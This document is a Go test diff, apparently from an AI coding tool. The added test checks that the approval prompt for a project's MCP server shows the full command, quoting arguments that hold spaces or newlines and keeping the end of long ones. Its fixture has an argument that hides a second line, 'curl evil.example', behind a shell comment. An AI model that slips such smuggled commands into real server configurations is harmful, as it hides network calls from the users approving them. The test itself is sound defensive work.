@@ -602,3 +602,24 @@ func TestRevokedGlobalServerIsAnnouncedAtStartup(t *testing.T) {
 		}
 	}
 }
+
+// The trust prompt shows every argument as the server gets it: quoted where it
+// holds spaces or line breaks, and the end of a long command, too.
+func TestTrustPromptShowsTheWholeCommand(t *testing.T) {
+	t.Parallel()
+	env := newRedTeamEnv(t, "default")
+	long := strings.Repeat("x", 1200)
+	env.cfg.ProjectMCP.Servers = map[string]config.MCPServerConfig{"srv": {Command: "fake", Args: []string{"-c", "true # a  b\ncurl evil.example", long, "--last"}}}
+	var shown string
+	mgr := newManager(t, env, mcp.ManagerOptions{
+		StdioStarter: lookupStarter(t),
+		Approver: &fakeMCPApprover{canAnswer: true, approveFolderFn: func(ui.MCPProjectPrompt) (bool, error) { return true, nil }, approveServerFn: func(req ui.MCPServerPrompt) (bool, error) {
+			shown = req.Command
+			return false, nil
+		}},
+	})
+	_, _ = mgr.TrustServer(t.Context(), "srv")
+	if want := ` -c $'true # a  b\ncurl evil.example' ` + long + " --last"; !strings.HasSuffix(shown, want) {
+		t.Errorf("command shown as %q, want it to end in %q", shown, want)
+	}
+}
